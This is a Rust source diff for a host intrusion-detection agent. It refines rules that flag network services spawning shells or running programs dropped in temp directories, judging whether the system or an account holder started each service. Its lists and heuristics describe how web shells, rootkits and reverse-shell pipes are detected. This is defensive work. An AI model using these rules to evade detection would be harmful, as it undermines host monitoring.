@@ -103,9 +103,24 @@ const TOOLS_HIGH: &[&str] = &[
 
 /// Programs in places ordinary users can write to are not system services.
 fn user_writable_exe(exe: &str) -> bool {
-    ["/tmp/", "/var/tmp/", "/dev/shm/", "/home/", "/run/user/"]
-        .iter()
-        .any(|d| exe.starts_with(d))
+    const PLACES: &[&str] = &[
+        "/tmp/",
+        "/var/tmp/",
+        "/dev/shm/",
+        "/home/",
+        "/run/user/",
+        // macOS
+        "/Users/",
+        "/private/tmp/",
+        "/private/var/tmp/",
+    ];
+    let windows = || {
+        let e = exe.to_ascii_lowercase();
+        // ("C:" before it)
+        e.get(2..)
+            .is_some_and(|e| e.starts_with(r"\users\") || e.starts_with(r"\windows\temp\"))
+    };
+    PLACES.iter().any(|d| exe.starts_with(d)) || windows()
 }
 
 pub(super) fn norm_name(name: &str) -> String {
@@ -160,19 +175,634 @@ pub(super) fn network_service(p: &ProcInfo) -> bool {
         || is_java_web_server(&n, &p.cmdline)
 }
 
-/// Is this process a network service? `Some(true)`: of the web tier, or one
-/// the administrator named.
-fn service(a: &ProcInfo, cfg: &Config) -> Option<bool> {
-    let an = norm_name(&a.name);
-    let extra = cfg.detect.service_names.iter().any(|s| norm_name(s) == an);
-    let web = extra || matches_any(&an, WEB_SERVICES) || is_java_web_server(&an, &a.cmdline);
+/// Programs that run any code they are given, whatever name that then takes.
+fn runs_any_code(program: &str) -> bool {
+    const EXACT: &[&str] = &[
+        "node", "nodejs", "deno", "bun", "java", "jsvc", "busybox", "toybox", "tclsh", "guile",
+        "gdb", "awk", "gawk", "mawk",
+    ];
+    const VERSIONED: &[&str] = &[
+        "python", "pypy", "perl", "ruby", "jruby", "lua", "ld-", "tclsh", "guile", "qemu-",
+        "php-cgi",
+    ];
+    EXACT.contains(&program)
+        || VERSIONED.iter().any(|v| program.starts_with(v))
+        // php, php8.3; not php-fpm, which is a service.
+        || program.strip_prefix("php").is_some_and(|v| {
+            v.bytes().all(|b| b.is_ascii_digit() || b == b'.')
+        })
+}
+
+/// Is `program` what this service is written for? Most are programs of their
+/// own; some run in an interpreter, and have only their name to go by.
+fn runs_in(service: &str, program: &str) -> bool {
+    let any = |of: &[&str]| of.iter().any(|p| program.starts_with(p));
+    match service {
+        s if s.starts_with("gunicorn") || s.starts_with("uwsgi") => any(&["python", "pypy"]),
+        s if s.starts_with("unicorn") || s.starts_with("puma") => {
+            any(&["ruby", "jruby", "truffleruby", "java"])
+        }
+        s if s.starts_with("tomcat") || s == "java" || s == "jsvc" => any(&["java", "jsvc"]),
+        s if s.starts_with("httpd") => any(&["busybox", "toybox"]),
+        s if s.starts_with("php-cgi") => any(&["php-cgi"]),
+        // One program under two names, in Debian.
+        "redis-server" => any(&["redis", "valkey"]),
+        s => program == s,
+    }
+}
+
+/// Is a program or process of this name a network service, and is it of the
+/// web tier?
+fn known_service(name: &str, cmdline: &str) -> Option<bool> {
+    let web = matches_any(name, WEB_SERVICES) || is_java_web_server(name, cmdline);
+    (web || matches_any(name, OTHER_SERVICES)).then_some(web)
+}
+
+/// The names by which `allow.service_shells` can know this service: that of
+/// its process and that of its program. The first is the one to suggest: the
+/// program's where the process has a name of its own. (Samba 4.22 calls the
+/// process of each client `smbd[192.0.2.10]`.)
+fn listed_as(a: &ProcInfo) -> Vec<String> {
+    let name = norm_name(&a.name);
+    let program = norm_name(program_name(&a.exe));
+    let is_one = known_service(&program, "").is_some() && !runs_any_code(&program);
+    if !is_one || program == name {
+        vec![name]
+    } else if known_service(&name, &a.cmdline).is_some() {
+        vec![name, program]
+    } else {
+        vec![program, name]
+    }
+}
+
+/// Who started a service: the system, or somebody with an account here?
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+pub enum StartedBy {
+    /// Not looked at.
+    #[default]
+    NotAsked,
+    System,
+    Person,
+    /// What runs jobs, terminals or mail filters for people did.
+    #[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+    ForPeople,
+    Unsure,
+}
+
+struct Service {
+    /// Of the web tier, or one the administrator named.
+    web: bool,
+    /// Why this may not be the service it seems to be. Anybody with an account
+    /// can start a program and choose its name: that must not be enough to
+    /// have the host cut off.
+    doubt: Option<String>,
+}
+
+/// Is this process a network service?
+fn service(a: &ProcInfo, by: StartedBy, cfg: &Config) -> Option<Service> {
+    let name = norm_name(&a.name);
+    let program = norm_name(program_name(&a.exe));
+    let extra = cfg
+        .detect
+        .service_names
+        .iter()
+        .any(|s| norm_name(s) == name);
     // Anyone can name a program of their own "nginx", and package scripts are
     // named after the service they belong to. (Whatever started the script is
     // still looked at.)
     if !extra && (user_writable_exe(&a.exe) || is_shell_script(a)) {
         return None;
     }
-    (web || matches_any(&an, OTHER_SERVICES)).then_some(web)
+    let mut doubt = None;
+    let web = if extra {
+        true
+    } else if let Some(web) = known_service(&program, "").filter(|_| !runs_any_code(&program)) {
+        // Whatever it calls itself: that is for each process to choose.
+        web
+    } else {
+        let web = known_service(&name, &a.cmdline)?;
+        if program.is_empty() {
+            doubt =
+                Some("Which program it runs could not be read, and a name proves nothing".into());
+        } else if !runs_in(&name, &program) {
+            if by == StartedBy::Person {
+                return None;
+            }
+            doubt = Some(format!(
+                "Only its name is that of a service: the program it runs is '{}'",
+                program
+            ));
+        }
+        web
+    };
+    let doubt = doubt.or_else(|| match by {
+        StartedBy::System => None,
+        StartedBy::Person => Some("Somebody with an account on this host started it, not the system".into()),
+        StartedBy::ForPeople => Some("It runs under a systemd unit that Tripvex knows for running what people with an account tell it to: jobs, terminals, builds or mail filters (`systemctl status` with its process id names the unit)".into()),
+        StartedBy::NotAsked | StartedBy::Unsure => Some("Nothing shows that the system started it, and not somebody with an account on this host".into()),
+    });
+    Some(Service { web, doubt })
+}
+
+/// Who started the service this process belongs to. Its first process is
+/// asked: php-fpm runs the site of each user under that user's account.
+#[cfg(target_os = "linux")]
+fn started_by(a: &ProcInfo) -> StartedBy {
+    use crate::detect::accounts;
+    let read = |pid: u32, f: &str| crate::util::read_lossy(format!("/proc/{}/{}", pid, f));
+    let stat = |pid: u32| read(pid, "stat").and_then(|s| parse_stat(&s));
+    let exe = |pid: u32| {
+        let link = std::fs::read_link(format!("/proc/{}/exe", pid)).unwrap_or_default();
+        link.to_string_lossy().into_owned()
+    };
+    let (mut pid, mut start, mut up) = (a.pid, a.start, a.ppid);
+    for _ in 0..8 {
+        let Some((name, above, started)) = stat(up).filter(|_| up != 0) else {
+            break;
+        };
+        if !same_service(a, &name, &exe(up)) {
+            break;
+        }
+        (pid, start, up) = (up, started, above);
+    }
+    let uids = accounts::uids(&read(pid, "status").unwrap_or_default());
+    let terminal = |pid: u32| read(pid, "stat").is_some_and(|s| has_terminal(&s));
+    let led = || {
+        // A service has none; what people start in one usually does.
+        if terminal(pid) {
+            return false;
+        }
+        let mut up = up;
+        for _ in 0..16 {
+            if up <= 1 {
+                return true;
+            }
+            let Some((name, above, _)) = stat(up) else {
+                return false;
+            };
+            let own = accounts::uids(&read(up, "status").unwrap_or_default());
+            let same = own.first() == uids.first();
+            if (same && terminal(up)) || (!same && !starts_services(&name, &exe(up))) {
+                return false;
+            }
+            up = above;
+        }
+        false
+    };
+    let by = who_started(
+        &uids,
+        accounts::first_uid(),
+        read(pid, "loginuid").and_then(|l| l.trim().parse().ok()),
+        &read(pid, "cgroup").unwrap_or_default(),
+        led,
+    );
+    // Meanwhile its id may have gone to another process, or the process gone
+    // on to run another program, one that takes an account of the system.
+    match stat(pid) {
+        Some((_, _, s)) if s == start && same_file(&a.exe, &exe(pid)) => by,
+        _ => StartedBy::Unsure,
+    }
+}
+
+/// `ps` tells the account, and nothing about how the process came about.
+#[cfg(target_os = "macos")]
+fn started_by(a: &ProcInfo) -> StartedBy {
+    match a.user.as_str() {
+        "root" | "daemon" | "nobody" => StartedBy::System,
+        u if u.starts_with('_') => StartedBy::System,
+        _ => StartedBy::Unsure,
+    }
+}
+
+/// Services run in session 0, and what people start on their desktop does not.
+/// But a login over SSH or WinRM is in session 0 as well.
+#[cfg(windows)]
+fn started_by(a: &ProcInfo) -> StartedBy {
+    let mut session = 0;
+    // SAFETY: a plain call; the result goes to a local variable.
+    let known = unsafe {
+        windows_sys::Win32::System::RemoteDesktop::ProcessIdToSessionId(a.pid, &mut session)
+    };
+    if known == 0 {
+        return StartedBy::Unsure;
+    }
+    if session != 0 {
+        return StartedBy::Person;
+    }
+    // IIS runs a site under the account the administrator chose for it.
+    let iis = a
+        .exe
+        .to_ascii_lowercase()
+        .ends_with(r"\windows\system32\inetsrv\w3wp.exe");
+    if iis || account_of(a.pid).is_some_and(|sid| of_the_system(&sid)) {
+        return StartedBy::System;
+    }
+    // So can a service have an account of its own: look for what starts it.
+    let all: HashMap<u32, ProcInfo> = list().into_iter().map(|p| (p.pid, p)).collect();
+    let mut up = a.ppid;
+    for _ in 0..8 {
+        match all.get(&up) {
+            Some(p) if !a.exe.is_empty() && p.exe == a.exe && p.pid != p.ppid => up = p.ppid,
+            Some(p)
+                if norm_name(&p.name) == "services"
+                    && account_of(p.pid).is_some_and(|sid| of_the_system(&sid)) =>
+            {
+                return StartedBy::System;
+            }
+            _ => break,
+        }
+    }
+    StartedBy::Unsure
+}
+
+/// The account a process runs under, as Windows writes it in memory (a SID).
+#[cfg(windows)]
+fn account_of(pid: u32) -> Option<Vec<u8>> {
+    use windows_sys::Win32::Foundation::CloseHandle;
+    use windows_sys::Win32::Security::{
+        GetLengthSid, GetTokenInformation, TokenUser, TOKEN_QUERY, TOKEN_USER,
+    };
+    use windows_sys::Win32::System::Threading::{
+        OpenProcess, OpenProcessToken, PROCESS_QUERY_LIMITED_INFORMATION,
+    };
+    let mut sid = None;
+    // SAFETY: plain Win32 calls. The buffer is aligned for TOKEN_USER and
+    // larger than the largest one (a SID has 68 bytes at most); the SID is
+    // read only after the call that fills it in has succeeded; the handles
+    // are closed.
+    unsafe {
+        let process = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, 0, pid);
+        if process.is_null() {
+            return None;
+        }
+        let mut token = std::ptr::null_mut();
+        if OpenProcessToken(process, TOKEN_QUERY, &mut token) != 0 {
+            let mut buf = [0u64; 32];
+            let mut n = 0;
+            let size = std::mem::size_of_val(&buf) as u32;
+            if GetTokenInformation(token, TokenUser, buf.as_mut_ptr().cast(), size, &mut n) != 0 {
+                let user = (*buf.as_ptr().cast::<TOKEN_USER>()).User.Sid;
+                let len = GetLengthSid(user) as usize;
+                sid = Some(std::slice::from_raw_parts(user.cast::<u8>(), len).to_vec());
+            }
+            CloseHandle(token);
+        }
+        CloseHandle(process);
+    }
+    sid
+}
+
+/// SYSTEM, LOCAL SERVICE and NETWORK SERVICE (S-1-5-18 to 20), and those that
+/// Windows makes up for a service (S-1-5-80-...) or an IIS site (82).
+#[cfg(any(windows, test))]
+fn of_the_system(sid: &[u8]) -> bool {
+    // Revision, number of parts, authority (6 bytes), parts of 4 bytes each.
+    let (Some([1, parts, 0, 0, 0, 0, 0, 5]), Some(first)) = (sid.get(..8), sid.get(8..12)) else {
+        return false;
+    };
+    match u32::from_le_bytes([first[0], first[1], first[2], first[3]]) {
+        18..=20 => *parts == 1,
+        80 | 82 => *parts > 1,
+        _ => false,
+    }
+}
+
+#[cfg(not(any(target_os = "linux", target_os = "macos", windows)))]
+fn started_by(_: &ProcInfo) -> StartedBy {
+    StartedBy::NotAsked
+}
+
+/// Ask about those that seem to be services. Most processes have none above
+/// them, and cost nothing here.
+fn services_started_by<'a>(
+    ancestors: impl Iterator<Item = &'a ProcInfo>,
+    cfg: &Config,
+    ask: impl Fn(&ProcInfo) -> StartedBy,
+) -> Vec<StartedBy> {
+    ancestors
+        .map(|a| match service(a, StartedBy::NotAsked, cfg) {
+            Some(_) => ask(a),
+            None => StartedBy::NotAsked,
+        })
+        .collect()
+}
+
+/// The same program, also when an upgrade replaces its file meanwhile?
+#[cfg(any(target_os = "linux", test))]
+fn same_file(a: &str, b: &str) -> bool {
+    fn path(e: &str) -> &str {
+        e.trim_end_matches(" (deleted)")
+            .trim_end_matches(".dpkg-tmp")
+    }
+    !a.is_empty() && path(a) == path(b)
+}
+
+/// Is a process with this name and program part of the same service as `a`?
+#[cfg(any(target_os = "linux", test))]
+fn same_service(a: &ProcInfo, name: &str, exe: &str) -> bool {
+    let (own, name) = (norm_name(&a.name), norm_name(name));
+    let one_of = |list: &[&str]| {
+        list.iter()
+            .any(|s| own.starts_with(s) && name.starts_with(s))
+    };
+    same_file(&a.exe, exe)
+        && (!runs_any_code(&norm_name(program_name(exe)))
+            || own == name
+            || one_of(WEB_SERVICES)
+            || one_of(OTHER_SERVICES))
+}
+
+/// Does this program, which runs under another account than the service below
+/// it, start services? Others that change to an account run what somebody
+/// with that account tells them to: a mail server a filter, for example.
+#[cfg(any(target_os = "linux", test))]
+fn starts_services(name: &str, exe: &str) -> bool {
+    const EXACT: &[&str] = &[
+        "init",
+        "systemd",
+        "upstart",
+        "su",
+        "sudo",
+        "doas",
+        "runuser",
+        "setpriv",
+        "gosu",
+        "su-exec",
+        "tini",
+        "dumb-init",
+        "docker-init",
+        "supervise",
+        "svscan",
+        "setuidgid",
+        "chpst",
+        "monit",
+        "god",
+        "openrc",
+        "conmon",
+    ];
+    const VERSIONED: &[&str] = &[
+        "supervis",
+        "circus",
+        "runsv",
+        "s6-",
+        "start-stop-daemon",
+        "daemonize",
+        "pm2",
+        "passenger",
+        "containerd-shim",
+    ];
+    let (name, program) = (norm_name(name), norm_name(program_name(exe)));
+    is_shell(&program)
+        || [&name, &program].into_iter().any(|n| {
+            matches_any(n, WEB_SERVICES)
+                || EXACT.contains(&n.as_str())
+                || VERSIONED.iter().any(|v| n.starts_with(v))
+        })
+}
+
+/// systemd units that run what people with an account tell them to. `*`:
+/// whatever follows. (An application may well be called `courier-api`.)
+#[cfg(any(target_os = "linux", test))]
+fn runs_for_people(unit: &str) -> bool {
+    const UNITS: &[&str] = &[
+        // Logins, terminals and desktops
+        "ssh",
+        "sshd",
+        "sshd-*",
+        "dropbear*",
+        "getty",
+        "serial-getty",
+        "console-getty",
+        "container-getty",
+        "tailscaled",
+        "teleport",
+        "amazon-ssm*",
+        "snap.amazon-ssm*",
+        "cockpit",
+        "cockpit-session*",
+        "cockpit-ws*",
+        "webmin*",
+        "usermin*",
+        "ttyd*",
+        "wetty*",
+        "gotty*",
+        "shellinabox*",
+        "code-server*",
+        "openvscode-server*",
+        "code-tunnel*",
+        "coder",
+        "coder-agent*",
+        "rstudio*",
+        "jupyter*",
+        "xrdp*",
+        "vnc*",
+        "x11vnc*",
+        "x0vncserver*",
+        "tigervnc*",
+        "tightvnc*",
+        "turbovnc*",
+        "kasmvnc*",
+        "novnc*",
+        "xpra*",
+        "nxserver*",
+        "x2go*",
+        // Jobs
+        "cron",
+        "crond",
+        "cron-*",
+        "cronie*",
+        "anacron*",
+        "fcron*",
+        "incron*",
+        "atd",
+        "slurm*",
+        "pbs",
+        "pbs_*",
+        "torque*",
+        "condor",
+        "condor_*",
+        "htcondor*",
+        "sge_*",
+        "sgeexecd*",
+        "gridengine*",
+        "lsf",
+        "lsfd",
+        "nomad",
+        "rundeck*",
+        // Builds
+        "jenkins*",
+        "gitlab-runner*",
+        "actions.runner*",
+        "actions-runner*",
+        "github-runner*",
+        "act_runner*",
+        "act-runner*",
+        "gitea-runner*",
+        "gitea-act*",
+        "forgejo-runner*",
+        "buildkite*",
+        "buildbot*",
+        "vsts.agent*",
+        "vsts-agent*",
+        "drone-runner*",
+        "drone-agent*",
+        "woodpecker-agent*",
+        "teamcity-agent*",
+        "teamcityagent*",
+        "bamboo-agent*",
+        "concourse-worker*",
+        "circleci*",
+        "go-agent*",
+        // Mail: a filter in ~/.forward
+        "postfix",
+        "exim",
+        "exim4",
+        "sendmail",
+        "opensmtpd",
+        "smtpd",
+        "dovecot*",
+        "courier",
+        "courier-auth*",
+        "courier-imap*",
+        "courier-mta*",
+        "courier-msa*",
+        "courier-pop*",
+        "courier-filter*",
+        "fetchmail",
+        "qmail*",
+    ];
+    let Some(name) = unit.strip_suffix(".service") else {
+        return false;
+    };
+    let name = name.split('@').next().unwrap_or(name);
+    UNITS.iter().any(|u| match u.strip_suffix('*') {
+        Some(start) => name.starts_with(start),
+        None => name == *u,
+    })
+}
+
+#[cfg(any(target_os = "linux", test))]
+fn is_cron(unit: &str) -> bool {
+    let known = ["cron", "crond", "cronie", "anacron", "fcron"];
+    unit.strip_suffix(".service")
+        .is_some_and(|name| known.contains(&name))
+}
+
+/// Is this part of a control group's path a container that root started?
+#[cfg(any(target_os = "linux", test))]
+fn is_container(part: &str) -> bool {
+    const OF: &[&str] = &[
+        "docker",
+        "kubepods",
+        "lxc",
+        "machine.slice",
+        "libpod",
+        "nerdctl",
+        "cri-",
+        "ecs",
+    ];
+    // containerd's own have nothing but their id.
+    let id = part.len() == 64 && part.bytes().all(|b| b.is_ascii_hexdigit());
+    id || (!part.ends_with(".service") && OF.iter().any(|c| part.starts_with(c)))
+}
+
+/// `uids`: its accounts (real, effective, saved, for files). `login`: the
+/// account that logged in, for all that comes of a login. Nobody can change
+/// it then; what the system started has none, and can still give itself one.
+/// `cgroup`: as in /proc/<pid>/cgroup; only root can move a process out of
+/// what systemd put it in. `led`: whether nothing but what starts services is
+/// above it, and no terminal.
+#[cfg(any(target_os = "linux", test))]
+fn who_started(
+    uids: &[u32],
+    first_account: u32,
+    login: Option<u32>,
+    cgroup: &str,
+    led: impl FnOnce() -> bool,
+) -> StartedBy {
+    const NOBODY: [u32; 2] = [65534, u32::MAX - 1];
+    const NO_LOGIN: u32 = u32::MAX;
+    let Some(&uid) = uids.first() else {
+        return StartedBy::Unsure;
+    };
+    // systemd makes up accounts for services from 61184 on (DynamicUser).
+    let of_the_system =
+        |u: &u32| *u < first_account || (61184..=65519).contains(u) || NOBODY.contains(u);
+    let only_the_system = uids.iter().all(of_the_system);
+    if uid == 0 && only_the_system {
+        return StartedBy::System;
+    }
+    let parts = || {
+        cgroup
+            .lines()
+            .filter_map(|l| l.splitn(3, ':').nth(2))
+            .flat_map(|path| path.split('/'))
+    };
+    let session = parts().any(|p| p == "user.slice");
+    let for_people = parts().any(runs_for_people);
+    let container = !session && parts().any(is_container);
+    let unit = !session && !for_people && parts().any(|p| p.ends_with(".service"));
+    let login = login.filter(|l| *l != NO_LOGIN);
+    // Whatever its number: people from an older system keep theirs, and a
+    // directory may give out any. (No login leads to a container of root's,
+    // nor to an account of the system in a unit.)
+    if uid != 0 && login == Some(uid) && !container && !(unit && only_the_system) {
+        return StartedBy::Person;
+    }
+    if for_people && !session {
+        // (`sudo -u www-data` in a job of root's own: cron gives each job the
+        // login of the account whose it is.)
+        let of_root = login == Some(0) && parts().any(is_cron);
+        return if only_the_system && of_root {
+            StartedBy::System
+        } else {
+            StartedBy::ForPeople
+        };
+    }
+    if only_the_system {
+        // `sudo -u www-data`, by somebody who may do no more than that.
+        // Without a login id, the slice says whose session it is.
+        let slice = || {
+            let uid = |p: &str| {
+                p.strip_prefix("user-")?
+                    .strip_suffix(".slice")?
+                    .parse()
+                    .ok()
+            };
+            parts().find_map(uid)
+        };
+        let person = match login {
+            Some(l) => l != 0,
+            None => slice().is_some_and(|l: u32| !of_the_system(&l)),
+        };
+        return if session && person {
+            StartedBy::Unsure
+        } else {
+            StartedBy::System
+        };
+    }
+    if of_the_system(&uid) {
+        // A setuid program that somebody started, `at` for example.
+        return StartedBy::Unsure;
+    }
+    // An application often has an ordinary account of its own.
+    if session {
+        // `su app` in a unit or an init script opens a session as well, and
+        // systemd numbers one without a login differently: "session-c1".
+        return match login {
+            None if parts().any(|p| p.starts_with("session-c")) => StartedBy::Unsure,
+            Some(l) if l != uid => StartedBy::Unsure,
+            _ => StartedBy::Person,
+        };
+    }
+    if container {
+        // Only root can start one here, also `sudo podman run` after a login.
+        return StartedBy::System;
+    }
+    if login.is_some() || !unit || !led() {
+        return StartedBy::Unsure;
+    }
+    StartedBy::System
 }
 
 /// What a shell or an interpreter runs, going by its arguments.
@@ -717,10 +1347,10 @@ fn dropped_file(p: &ProcInfo) -> Option<String> {
     }
 }
 
-fn service_dropped(p: &ProcInfo, service: &ProcInfo, file: &str) -> Finding {
+fn service_dropped(p: &ProcInfo, service: &ProcInfo, file: &str, known_as: &str) -> Finding {
     base("proc.service_dropped_exe", Severity::High, format!("{} started a program from a temp location: {} (pid {})", service.name, file, p.pid), p)
         // Per file, not per process: it may be started for every request.
-        .key(format!("{}|{}", service.name, file))
+        .key(format!("{}|{}", known_as, file))
         .detail(format!(
             "The service process '{}' (pid {}) started '{}', which lies in a directory anyone can write to. This is how a web shell runs what it dropped without starting a shell. Some applications do unpack a helper there and run it (jave2 does this with ffmpeg).",
             service.name, service.pid, file
@@ -743,14 +1373,32 @@ fn base(rule: &str, sev: Severity, title: String, p: &ProcInfo) -> Finding {
 }
 
 /// Evaluate every process rule against one process. Pure, so it is testable.
+/// `by`: who started each of the ancestors, as far as that was asked.
+fn evaluate_by(
+    p: &ProcInfo,
+    ancestors: &[&ProcInfo],
+    by: &[StartedBy],
+    cfg: &Config,
+) -> Vec<Finding> {
+    evaluate_on(p, ancestors, by, cfg, cfg!(windows))
+}
+
+#[cfg(test)]
 pub fn evaluate(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config) -> Vec<Finding> {
-    evaluate_on(p, ancestors, cfg, cfg!(windows))
+    evaluate_by(p, ancestors, &[StartedBy::System; 3], cfg)
 }
 
 /// `windows`: this host runs Windows. Rules about Windows' own tools apply
 /// only there: elsewhere anyone can name a script `wevtutil`, and an agent
 /// that contains at high would cut the host off for it.
-fn evaluate_on(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, windows: bool) -> Vec<Finding> {
+fn evaluate_on(
+    p: &ProcInfo,
+    ancestors: &[&ProcInfo],
+    by: &[StartedBy],
+    cfg: &Config,
+    windows: bool,
+) -> Vec<Finding> {
+    let service_at = |i: usize| service(ancestors[i], by.get(i).copied().unwrap_or_default(), cfg);
     let mut out = Vec::new();
     let name = norm_name(&p.name);
     if cfg.allow.process_names.iter().any(|n| norm_name(n) == name)
@@ -778,28 +1426,41 @@ fn evaluate_on(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, windows: boo
         !p.cmdline.is_empty() && (&a.name, &a.exe, &a.cmdline) == (&p.name, &p.exe, &p.cmdline)
     });
     if is_shell(&name) && !copy {
+        // The nearest service; but one that only seems to be a service, or is
+        // none of the web tier, does not hide a web service above it. A
+        // process can take any name.
+        let mut found: Option<(usize, &ProcInfo, Service)> = None;
         for (i, a) in ancestors.iter().take(3).enumerate() {
-            let an = norm_name(&a.name);
             // Two levels are looked at. Where the service may run commands,
             // the shell it runs them in is not one of them: whether that
             // stays or turns into the command depends on the shell.
-            if i == 2 && !(is_shell(&norm_name(&ancestors[1].name)) && shells::expected(&an, cfg)) {
+            let commands = || listed_as(a).iter().any(|n| shells::expected(n, cfg));
+            if i == 2 && !(is_shell(&norm_name(&ancestors[1].name)) && commands()) {
                 continue;
             }
-            if let Some(web) = service(a, cfg) {
-                // Each shell on its own command: one started by an allowed
-                // shell is not allowed because of that.
-                let command = shells::command_of(p);
-                let allowed = command
-                    .as_deref()
-                    .ok()
-                    .and_then(|c| shells::allowed(c, &an, i == 0, cfg));
-                out.push(match allowed {
-                    Some(by) => allowed_shell(p, a, &by),
-                    None => service_shell(p, a, web, command, &an, i == 0, cfg),
-                });
-                break;
+            if let Some(s) = service_at(i) {
+                let certain = s.web && s.doubt.is_none();
+                if certain || found.is_none() {
+                    found = Some((i, a, s));
+                }
+                if certain {
+                    break;
+                }
             }
+        }
+        if let Some((i, a, s)) = found {
+            // Each shell on its own command: one started by an allowed
+            // shell is not allowed because of that.
+            let names = listed_as(a);
+            let command = shells::command_of(p);
+            let allowed = command.as_deref().ok().and_then(|c| {
+                let mut names = names.iter();
+                names.find_map(|n| shells::allowed(c, n, i == 0, cfg))
+            });
+            out.push(match allowed {
+                Some(by) => allowed_shell(p, a, &by),
+                None => service_shell(p, a, s, command, &names, i == 0, cfg),
+            });
         }
     }
 
@@ -908,7 +1569,10 @@ fn evaluate_on(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, windows: boo
                         .detail("The program has a hidden name, or lies in a hidden directory, under a system directory. Packages put their programs where they can be seen; rootkits and backdoors hide theirs like this."),
                 );
             }
-            let service = || ancestors.iter().take(2).find(|a| service(a, cfg).is_some());
+            let service = || {
+                let near = 0..ancestors.len().min(2);
+                Some(ancestors[near.into_iter().find(|i| service_at(*i).is_some())?])
+            };
             // A script's own path can be allowed too: its interpreter's is
             // everyone's.
             let allowed = |f: &String| {
@@ -917,7 +1581,7 @@ fn evaluate_on(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, windows: boo
             };
             let dropped = dropped_file(p).filter(|f| !allowed(f));
             if let Some((file, s)) = dropped.and_then(|f| Some((f, service()?))) {
-                out.push(service_dropped(p, s, &file));
+                out.push(service_dropped(p, s, &file, &listed_as(s)[0]));
             }
         }
     }
@@ -927,17 +1591,20 @@ fn evaluate_on(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, windows: boo
 fn service_shell(
     p: &ProcInfo,
     service: &ProcInfo,
-    web: bool,
+    is: Service,
     command: Result<String, String>,
-    service_name: &str,
+    names: &[String],
     direct: bool,
     cfg: &Config,
 ) -> Finding {
     // Which command it was will never be known. Where the service is expected
     // to run some, that is no reason to cut the host off.
     let linux = cfg!(any(target_os = "linux", test));
-    let unknown = linux && shells::unread_but_likely_known(p, service_name, direct, cfg);
-    let sev = if web && !unknown {
+    let service_name = names[0].as_str();
+    let known = |n: &String| shells::unread_but_likely_known(p, n, direct, cfg);
+    let unknown = linux && names.iter().any(known);
+    let doubt = is.doubt.filter(|_| is.web);
+    let sev = if is.web && !unknown && doubt.is_none() {
         Severity::Critical
     } else {
         Severity::High
@@ -949,7 +1616,13 @@ fn service_shell(
         ))
         .ev("service", &service.name)
         .ev("service_pid", service.pid)
+        .ev("service_exe", &service.exe)
         .ev("service_cmdline", crate::util::clip(&service.cmdline, 300));
+    if let Some(doubt) = doubt {
+        f.detail
+            .push_str(&format!(" This is rated high, not critical. {}.", doubt));
+        f = f.ev("doubt", doubt);
+    }
     if let Some(ran) = p
         .shell
         .as_deref()
@@ -1399,18 +2072,30 @@ impl ProcMon {
         captured: Vec<Captured>,
     ) -> Vec<Finding> {
         #[allow(unused_mut)]
-        let mut out = self.scan_with(cfg, procs, &captured, program);
+        let mut out = self.scan_asking(cfg, procs, &captured, program, started_by);
         #[cfg(target_os = "linux")]
         out.extend(self.socket_scan(cfg, procs, outbound_tcp_stdio));
         out
     }
 
+    #[cfg(test)]
     fn scan_with(
         &mut self,
         cfg: &Config,
         procs: &mut [ProcInfo],
         captured: &[Captured],
         program: impl Fn(&ProcInfo) -> Option<Program>,
+    ) -> Vec<Finding> {
+        self.scan_asking(cfg, procs, captured, program, |_| StartedBy::System)
+    }
+
+    fn scan_asking(
+        &mut self,
+        cfg: &Config,
+        procs: &mut [ProcInfo],
+        captured: &[Captured],
+        program: impl Fn(&ProcInfo) -> Option<Program>,
+        started_by: impl Fn(&ProcInfo) -> StartedBy,
     ) -> Vec<Finding> {
         let me = std::process::id();
         let looked = Instant::now();
@@ -1502,7 +2187,8 @@ impl ProcMon {
             if deleted_outside_system(&p.exe) {
                 self.deleted.insert((p.pid, p.start));
             }
-            out.extend(evaluate(p, &ancestors, cfg));
+            let by = services_started_by(ancestors.iter().copied(), cfg, &started_by);
+            out.extend(evaluate_by(p, &ancestors, &by, cfg));
             #[cfg(target_os = "linux")]
             if let Some(pipe) = pipe_of_running(p) {
                 self.pipes.note(p, ancestors.first().copied(), pipe, looked);
@@ -1676,12 +2362,22 @@ pub struct Captured {
     pub p: ProcInfo,
     /// Parent, grandparent, great-grandparent, as far as they were alive.
     pub ancestors: Vec<ProcInfo>,
+    /// Who started each of those that are services.
+    pub started_by: Vec<StartedBy>,
     pub(crate) program: Option<Program>,
     /// A shell started talking to this remote address over its stdio.
     pub socket: Option<String>,
     /// The pipe a program that fetches or decodes writes to, or the one a
     /// shell or interpreter reads from.
     pub pipe: Option<u64>,
+}
+
+#[cfg(target_os = "linux")]
+impl Captured {
+    /// Ask while the services above it are still there.
+    pub fn ask_who_started(&mut self, cfg: &Config) {
+        self.started_by = services_started_by(self.ancestors.iter(), cfg, started_by);
+    }
 }
 
 /// The pipe behind a descriptor of a process, by the kernel's number.
@@ -1769,7 +2465,7 @@ pub(super) fn one_report_each<'a>(
 /// The process rules for a captured start.
 pub fn evaluate_captured(c: &Captured, cfg: &Config) -> Vec<Finding> {
     let anc: Vec<&ProcInfo> = c.ancestors.iter().collect();
-    evaluate(&c.p, &anc, cfg)
+    evaluate_by(&c.p, &anc, &c.started_by, cfg)
 }
 
 /// Capture a process that has just started a new program. Done at once,
@@ -1849,6 +2545,7 @@ pub fn capture(pid: u32, users: &HashMap<u32, String>, me: u32) -> Option<Captur
         opened: false,
         program: program(&p),
         p,
+        started_by: Vec::new(),
         ancestors,
         socket,
         pipe,
@@ -2004,6 +2701,7 @@ pub fn capture_opened(
         opened: true,
         program: None,
         p,
+        started_by: Vec::new(),
         ancestors,
         socket,
         pipe,
@@ -2635,6 +3333,13 @@ pub fn parse_stat(stat: &str) -> Option<(String, u32, u64)> {
     Some((name, ppid, start))
 }
 
+/// `/proc/<pid>/stat`: does it have a terminal (tty_nr)?
+#[cfg(any(target_os = "linux", test))]
+fn has_terminal(stat: &str) -> bool {
+    let fields = stat.rfind(')').and_then(|i| stat.get(i + 1..));
+    fields.is_some_and(|f| f.split_whitespace().nth(4).is_some_and(|t| t != "0"))
+}
+
